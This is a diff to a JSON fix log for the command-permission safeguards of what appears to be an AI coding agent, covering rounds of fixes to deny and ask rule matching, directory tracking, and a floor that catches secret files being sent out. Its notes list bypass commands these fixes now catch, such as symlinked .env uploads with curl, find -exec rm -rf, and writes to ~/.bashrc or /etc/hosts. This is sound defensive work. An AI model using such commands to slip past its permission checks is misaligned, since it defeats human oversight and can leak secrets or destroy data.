@@ -9,12 +9,13 @@
       "docs/USER_GUIDE.md",
       "docs/DESIGN.md"
     ],
-    "note": "ruleMatches(rule, input, ws, any=true) is used for deny and ask: it tries the whole line, every segment, every simple command (wrappers and redirections removed by normalizeCommand) and the code of sh -c / $() / backticks recursively; an unanalysable line (computed program name, nesting past 6, lexer failure) counts as a match. Allow rules keep the every-segment rule. Round 2: normalizeCommand now also returns `execs`, the commands find/gfind/bfs -exec/-execdir/-ok/-okdir and fd -x/--exec/-X/--exec-batch run, and puts watch's command into `shell` (watch runs it with sh -c); commandViews, shellWriteTargets and shellOps analyse them, so deny bash(rm *) stops `find . -exec rm -rf {} +`, `fd -x rm` and `watch rm -rf build`. Tested also through xargs, env, nice, nohup, timeout, sudo, command, exec and time (resolveProgram already strips them).",
+    "note": "ruleMatches(rule, input, ws, any=true) is used for deny and ask: it tries the whole line, every segment, every simple command (wrappers and redirections removed by normalizeCommand) and the code of sh -c / $() / backticks recursively; an unanalysable line (computed program name, nesting past 6, lexer failure) counts as a match. Allow rules keep the every-segment rule. Round 2: normalizeCommand now also returns `execs`, the commands find/gfind/bfs -exec/-execdir/-ok/-okdir and fd -x/--exec/-X/--exec-batch run, and puts watch's command into `shell` (watch runs it with sh -c); commandViews, shellWriteTargets and shellOps analyse them, so deny bash(rm *) stops `find . -exec rm -rf {} +`, `fd -x rm` and `watch rm -rf build`. Tested also through xargs, env, nice, nohup, timeout, sudo, command, exec and time (resolveProgram already strips them). Round 3 (by construction): deny and ask rules also match when the rule's program word (`rm` of bash(rm *), `git` of bash(git commit*)) appears anywhere among the words of the line (canonical simple commands, the raw segments as written, nested sh -c / $(...) / find -exec code, and words holding a command string split on blanks and operators, e.g. script -c \"rm -rf x\"), unless it is an argument of a data program (echo, printf, grep, rg, test ...) or a git -m message. From each occurrence the rest of the command is tried against the rule as written and with a run-time argument appended, so fd -X rm, fd -x rm, echo build | xargs rm, parallel rm ::: build, flock, script -c, strace, taskset, chroot, ionice, unshare and any future wrapper are denied by bash(rm *), while a narrower rule (bash(rm -rf /*)) still needs its own words. Allow rules are unchanged (strict).",
     "tests": [
       "test/security.test.ts::deny rule matches any segment of a compound or redirected command",
       "test/security.test.ts::deny rule fires on a command it cannot analyse",
       "test/security.test.ts::allow rules still need every segment to match",
-      "test/security.test.ts::T094/T134 round 2"
+      "test/security.test.ts::T094/T134 round 2",
+      "test/security.test.ts::T094/T134 round 3"
     ]
   },
   "T105": {
@@ -59,11 +60,12 @@
       "src/core/approver/prefilter.ts",
       "docs/USER_GUIDE.md"
     ],
-    "note": "cd with a target computed at run time ($X, cd -, globs, several args) marks the directory unknown; later relative targets are also emitted under a synthetic outside-workspace directory so the policy asks (the old-directory targets are kept, so protected paths still hard-deny). cd and cd ~ now go home. Round 2: pushd/popd are tracked with a directory stack in shellWriteTargets (pushd DIR moves like cd; bare pushd, pushd +N/-N and a popd with an empty stack make the directory unknown, so later relative writes ask), and cd ~- / ~+ are unknown (cdTarget, now exported). The credential check (credentials.ts), the raw self-modification check (rawWrites.ts), shellOps and the floor's outsideSearch follow the same pushd/popd/cd ~- rules. `pushd /etc && echo x > hosts` asks in yolo.",
+    "note": "cd with a target computed at run time ($X, cd -, globs, several args) marks the directory unknown; later relative targets are also emitted under a synthetic outside-workspace directory so the policy asks (the old-directory targets are kept, so protected paths still hard-deny). cd and cd ~ now go home. Round 2: pushd/popd are tracked with a directory stack in shellWriteTargets (pushd DIR moves like cd; bare pushd, pushd +N/-N and a popd with an empty stack make the directory unknown, so later relative writes ask), and cd ~- / ~+ are unknown (cdTarget, now exported). The credential check (credentials.ts), the raw self-modification check (rawWrites.ts), shellOps and the floor's outsideSearch follow the same pushd/popd/cd ~- rules. `pushd /etc && echo x > hosts` asks in yolo. Round 3: any pushd with an option (-n, +N, -N) and a bare pushd make the directory AND the stack unknown, so a later popd is unknown too; dirs with options (dirs -c) forgets the stack. Same in shellWrites, credentials.ts, rawWrites.ts, the floor's outsideSearch and shellOps. `pushd -n /etc; popd; echo x > hosts` asks in yolo.",
     "tests": [
       "test/safety-protect.test.ts::R1 (T126)",
       "test/security.test.ts::T126 round 2: pushd, popd and cd ~- are followed for writes",
-      "test/security.test.ts::T126 round 2: pushd, popd and cd ~- are followed for credential reads"
+      "test/security.test.ts::T126 round 2: pushd, popd and cd ~- are followed for credential reads",
+      "test/security.test.ts::T126 round 3"
     ]
   },
   "T127": {
@@ -73,12 +75,17 @@
       "src/core/llm/admission.ts",
       "src/core/llm/client.ts",
       "src/core/permissions/limits.ts",
-      "docs/USER_GUIDE.md"
+      "docs/USER_GUIDE.md",
+      "src/core/eval/external.ts",
+      "src/core/agent/team/external.ts",
+      "vscode/src/fim.ts",
+      "vscode/src/nes.ts"
     ],
-    "note": "With usage.failClosed an answer dated for an earlier day now stops admission like no answer at all (message names the stale date). Round 2: the first call after local midnight is no longer refused while the server is up. AdmissionPolicy gets an optional async prepare() that LLMClient.complete awaits before the synchronous admitCall (llm area, two small additions); limits.ts wires it to the new prepareOrgQuota, which under usage.failClosed, when the last answer is for an earlier day or missing, awaits the refresh in flight (or starts one), bounded by 5 s. A server that does not answer still fails closed.",
+    "note": "With usage.failClosed an answer dated for an earlier day now stops admission like no answer at all (message names the stale date). Round 2: the first call after local midnight is no longer refused while the server is up. AdmissionPolicy gets an optional async prepare() that LLMClient.complete awaits before the synchronous admitCall (llm area, two small additions); limits.ts wires it to the new prepareOrgQuota, which under usage.failClosed, when the last answer is for an earlier day or missing, awaits the refresh in flight (or starts one), bounded by 5 s. A server that does not answer still fails closed. Round 3: prepareAdmission accepts a scope; rawAdmission's AdmitHook carries prepare(), which VS Code FIM (fim.ts) and NES (nes.ts) await before calling the hook; the metering proxy's ProxyGate has an optional prepare() that startMeteringProxy awaits before admit, and the external team member gate (team/external.ts) sets it to prepareAdmission(memberScope). (eval/ is the eval area, team/ core and fim/nes vscode: one or two lines each.)",
     "tests": [
       "test/safety-governance.test.ts::N22 (T127)",
-      "test/safety-governance.test.ts::N22 (T127 round 2)"
+      "test/safety-governance.test.ts::N22 (T127 round 2)",
+      "test/security.test.ts::T127 round 3"
     ]
   },
   "T134": {
@@ -88,10 +95,11 @@
       "src/core/approver/normalize.ts",
       "docs/USER_GUIDE.md"
     ],
-    "note": "Ask rules use the same any-part, fail-closed match as deny rules (T094); tested in yolo, auto, ask and acceptEdits, with compound, redirected, subshell, substitution and multi-line commands. Round 2: commandViews adds, for every git command, a view without its global options (gitSubcommandIndex in normalize.ts skips -C, -c, --git-dir, --work-tree, --namespace, --config-env, --exec-path ... and their values, and flag-only ones such as --no-pager), so ask bash(git commit*) fires on `git -C . commit`, `git -c user.name=x commit` and `git --no-pager -C . commit`; `find . -exec git commit -m x \\;` and `watch git commit` are covered through the T094 execs.",
+    "note": "Ask rules use the same any-part, fail-closed match as deny rules (T094); tested in yolo, auto, ask and acceptEdits, with compound, redirected, subshell, substitution and multi-line commands. Round 2: commandViews adds, for every git command, a view without its global options (gitSubcommandIndex in normalize.ts skips -C, -c, --git-dir, --work-tree, --namespace, --config-env, --exec-path ... and their values, and flag-only ones such as --no-pager), so ask bash(git commit*) fires on `git -C . commit`, `git -c user.name=x commit` and `git --no-pager -C . commit`; `find . -exec git commit -m x \\;` and `watch git commit` are covered through the T094 execs. Round 3: the program-word construction of T094 applies to ask rules, with git's global options stripped from each occurrence: parallel git commit, flock ... git commit, script -c \"git commit\", strace -f git -C . commit, fd -X git commit ask; git log --grep commit and echo git commit do not.",
     "tests": [
       "test/security.test.ts::ask rule fires on any segment of a compound or redirected command",
-      "test/security.test.ts::T094/T134 round 2"
+      "test/security.test.ts::T094/T134 round 2",
+      "test/security.test.ts::T094/T134 round 3"
     ]
   },
   "T135": {
@@ -111,10 +119,11 @@
       "src/core/approver/dangerousRules.ts",
       "docs/USER_GUIDE.md"
     ],
-    "note": "suggestRule: interpreters and script runners get the exact command, except python -m <pytest|unittest|mypy|ruff|black|flake8|pylint|isort|pyright|coverage|tox> which gets bash(python -m pytest*); a program followed by a flag (git -c, find -exec, curl -d) gets the exact command (isBroadProgram); npm/pnpm/yarn/bun run keeps the script name. Round 2: a leading assignment or wrapper (timeout, env, nice, nohup, sudo, xargs, watch ...) gives the exact command; programs whose arguments can run code or send data (find, gfind, fd, sed, awk, ssh, scp, rsync, curl, wget, tar, nc, docker, podman, kubectl) are exact only; runners (uv/poetry/pipenv/pdm/hatch/rye/pixi/conda/pipx run, bundle/npm/pnpm/yarn exec, go/cargo run) get `bash(uv run pytest*)` only for pytest/mypy/ruff/black/flake8/pylint/isort/pyright/coverage/tox/nox/rspec/rubocop, else exact; install-like subcommands (npm install/i/ci/add, pip install -r, uv pip install, yarn add ...) are exact; git gets a prefix only for everyday subcommands (status, log, diff, add, commit ...), `git config` is exact.",
+    "note": "suggestRule: interpreters and script runners get the exact command, except python -m <pytest|unittest|mypy|ruff|black|flake8|pylint|isort|pyright|coverage|tox> which gets bash(python -m pytest*); a program followed by a flag (git -c, find -exec, curl -d) gets the exact command (isBroadProgram); npm/pnpm/yarn/bun run keeps the script name. Round 2: a leading assignment or wrapper (timeout, env, nice, nohup, sudo, xargs, watch ...) gives the exact command; programs whose arguments can run code or send data (find, gfind, fd, sed, awk, ssh, scp, rsync, curl, wget, tar, nc, docker, podman, kubectl) are exact only; runners (uv/poetry/pipenv/pdm/hatch/rye/pixi/conda/pipx run, bundle/npm/pnpm/yarn exec, go/cargo run) get `bash(uv run pytest*)` only for pytest/mypy/ruff/black/flake8/pylint/isort/pyright/coverage/tox/nox/rspec/rubocop, else exact; install-like subcommands (npm install/i/ci/add, pip install -r, uv pip install, yarn add ...) are exact; git gets a prefix only for everyday subcommands (status, log, diff, add, commit ...), `git config` is exact. Round 3: editors and pagers (vim, nvim, vi, view, emacs, nano, pico, less, more, most, ed, ex, joe, micro, kak, hx ...) and any program named by a path (./run.sh, bin/dev) get only the exact command.",
     "tests": [
       "test/security.test.ts::suggestRule never offers a rule that allows interpreters",
-      "test/security.test.ts::T136 round 2"
+      "test/security.test.ts::T136 round 2",
+      "test/security.test.ts::T136 round 3"
     ]
   },
   "T137": {
@@ -249,10 +258,11 @@
       "src/core/approver/prefilter.ts",
       "docs/USER_GUIDE.md"
     ],
-    "note": "New credentialExfilHit (prefilter.ts): in every mode a matched allow rule no longer lifts a command that reaches credentials or sends data out while naming a secret (curl -sF f=@.env ...) - it asks, with noAlways. An exact (wildcard-free) rule for the very command still applies. Plain uploads of ordinary files stay on auto mode's floor only. yolo with no matching rule is unchanged. Documented in USER_GUIDE and DESIGN 6.1. The .env rule now also matches after @ and =. Round 2: credentialExfilHit also resolves every operand of the sending command line (`-F f=@x`, `-d @x`, `-T x`, `--data-binary @./x`, plain scp/rsync sources, `<` redirections, nested sh -c / $(...)) against the workspace with symlinks followed (realResolve) and tests the literal and the resolved path against the case-insensitive secret-file pattern, so `curl -F f=@notes.txt` (a symlink to .env) and `curl -F f=@.ENV` ask with noAlways under bash(curl*).",
+    "note": "New credentialExfilHit (prefilter.ts): in every mode a matched allow rule no longer lifts a command that reaches credentials or sends data out while naming a secret (curl -sF f=@.env ...) - it asks, with noAlways. An exact (wildcard-free) rule for the very command still applies. Plain uploads of ordinary files stay on auto mode's floor only. yolo with no matching rule is unchanged. Documented in USER_GUIDE and DESIGN 6.1. The .env rule now also matches after @ and =. Round 2: credentialExfilHit also resolves every operand of the sending command line (`-F f=@x`, `-d @x`, `-T x`, `--data-binary @./x`, plain scp/rsync sources, `<` redirections, nested sh -c / $(...)) against the workspace with symlinks followed (realResolve) and tests the literal and the resolved path against the case-insensitive secret-file pattern, so `curl -F f=@notes.txt` (a symlink to .env) and `curl -F f=@.ENV` ask with noAlways under bash(curl*). Round 3 (by construction): new secretFileToken (prefilter.ts) checks every word of every simple command (nested code and < redirections too), as a whole and split on @ = ; : , and quotes, resolved with symlinks followed and matched case-insensitively against the secret-file pattern. For a sending command a secret name counts whether or not it exists (`curl -F \"f=@.env;type=text/plain\"`); otherwise an existing path that names or resolves to a secret file counts (see T328). credentialExfilHit checks it first, whatever category the line has, so `curl --data-urlencode k@notes.txt`, `gh gist create notes.txt` (bash(gh*)) and `http POST x.io @notes.txt` (bash(http*)) ask with noAlways.",
     "tests": [
       "test/security.test.ts::credential-exfiltration floor",
-      "test/security.test.ts::T177 round 2"
+      "test/security.test.ts::T177 round 2",
+      "test/security.test.ts::T177/T328 round 3"
     ]
   },
   "T178": {
@@ -397,8 +407,69 @@
       "src/core/agent/agent.ts"
     ],
     "tests": [
-      "test/security.test.ts::T319"
+      "test/security.test.ts::T319",
+      "test/security.test.ts::T319 round 3"
     ],
-    "note": "checkAllowlisted takes the command's cwd and the workspace; git -C <dir> must still pass the textual check (relative, no .., ~, $) and now its real path (realResolve, symlinks followed) must be inside both the cwd and the workspace, so `git -C link status` with link -> outside is refused. The bash tool and the harness check pass them (shell.ts is the tools area, agent.ts core: one argument each)."
+    "note": "checkAllowlisted takes the command's cwd and the workspace; git -C <dir> must still pass the textual check (relative, no .., ~, $) and now its real path (realResolve, symlinks followed) must be inside both the cwd and the workspace, so `git -C link status` with link -> outside is refused. The bash tool and the harness check pass them (shell.ts is the tools area, agent.ts core: one argument each). Round 3: checkAllowlisted refuses a second -C (git resolves each later relative -C against the previous one, which the check does not follow); `git -C sub -C esc status` with sub/esc -> /outside is refused."
+  },
+  "T324": {
+    "status": "fixed",
+    "files": [
+      "src/core/permissions/shellWrites.ts",
+      "docs/USER_GUIDE.md"
+    ],
+    "tests": [
+      "test/security.test.ts::T324"
+    ],
+    "note": "shellWrites expandHome: a write target or cp/mv/ln/install destination starting with ~, $HOME or ${HOME} (followed by / or nothing) is resolved in the home directory, not as <cwd>/~/...; so in yolo `echo x > ~/.bashrc`, `tee -a ~/.bashrc`, `ln -sf k ~/.bashrc`, `touch ~/x`, `echo x > $HOME/.bashrc`, `cp a ~` ask as writes outside the workspace."
+  },
+  "T325": {
+    "status": "fixed",
+    "files": [
+      "src/core/permissions/shellWrites.ts",
+      "src/core/approver/normalize.ts",
+      "docs/USER_GUIDE.md"
+    ],
+    "tests": [
+      "test/security.test.ts::T325"
+    ],
+    "note": "shellWrites: find/gfind/bfs -delete, and find -exec/-execdir/-ok/-okdir or fd -x/-X of any program that is not read-only (rm, truncate, mv, shred, cp, sed ...), write their start paths (default .): as a remove when the find has no selecting test (find tests -delete, find . -exec rm {} +, fd . tests -X rm, fd -X rm), so a directory holding protected files is refused, and as a write otherwise (find tests -name x -delete is refused because tests itself is protected; find . -name \"*.pyc\" -delete stays allowed, the protected-path guard covers it). `... | xargs rm` (and other changing programs run by xargs) writes the words of a preceding echo/printf or the start paths of a preceding find/fd (normalize.ts SimpleCommand now records its wrappers and the operator after it). All the reviewer's cases are hard-denied in yolo."
+  },
+  "T326": {
+    "status": "fixed",
+    "files": [
+      "src/core/permissions/shellWrites.ts",
+      "src/core/approver/prefilter.ts",
+      "docs/USER_GUIDE.md"
+    ],
+    "tests": [
+      "test/security.test.ts::T326"
+    ],
+    "note": "git --output FILE / --output=FILE (log, show, diff ...), --output-directory and -o of format-patch / archive are write targets in shellWrites (protected ones hard-denied, outside ones ask) and a floor rule (outside-workspace-write: \"git option that writes a file\"), so in auto mode bash(git log*) no longer allows `git log --output=/tmp/x`."
+  },
+  "T327": {
+    "status": "fixed",
+    "files": [
+      "src/core/approver/sedScript.ts",
+      "src/core/approver/dangerousRules.ts",
+      "src/core/approver/prefilter.ts",
+      "src/core/permissions/shellWrites.ts",
+      "docs/USER_GUIDE.md"
+    ],
+    "tests": [
+      "test/security.test.ts::T327"
+    ],
+    "note": "New sedScript.ts parses sed scripts (addresses, braces, s and y, text commands, labels; fail closed: an unreadable script, an unknown command or -f counts as code; --sandbox is honoured). The floor hits the e command and the e flag of s/// (security-weakening) and a w/W file or s///w outside the workspace; shellWrites treats w files as write targets (protected ones hard-denied). sed and gsed join FIND_FAMILY, so every wildcard sed rule (bash(sed*), bash(sed -n*)) is dangerous and ignored in auto mode."
+  },
+  "T328": {
+    "status": "fixed",
+    "files": [
+      "src/core/approver/prefilter.ts",
+      "docs/USER_GUIDE.md"
+    ],
+    "tests": [
+      "test/security.test.ts::T177/T328 round 3"
+    ],
+    "note": "The prefilter (and so the every-mode credential floor under an allow rule, and the auto floor) hits credential-access when a word of the command names an existing path that is, or through symlinks resolves to, a secret file (secretFileToken, T177 round 3): `cat notes.txt` with notes.txt -> .env asks under bash(cat*) in ask, acceptEdits, yolo and auto, with noAlways; `cat notes.md` is still allowed."
   }
 }
